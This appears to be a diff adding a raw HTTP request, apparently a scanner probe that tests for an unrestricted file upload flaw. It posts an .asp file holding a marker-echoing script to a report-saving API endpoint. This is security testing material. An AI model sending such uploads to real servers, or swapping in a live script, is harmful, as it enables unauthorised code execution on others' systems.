@@ -1,0 +1,10 @@
+POST /api/Report/SaveNewReport?rptId=2 HTTP/1.1
+Host:
+Content-Type: multipart/form-data; boundary=7e14e267b081de44454417c892579161b33a66cefc9023d14918e3be82cf
+
+--7e14e267b081de44454417c892579161b33a66cefc9023d14918e3be82cf
+Content-Disposition: form-data; name="file"; filename="8Eb583cB.asp"
+Content-Type: application/octet-stream
+
+<%Response.Write("A735FBD4")%>
+--7e14e267b081de44454417c892579161b33a66cefc9023d14918e3be82cf--
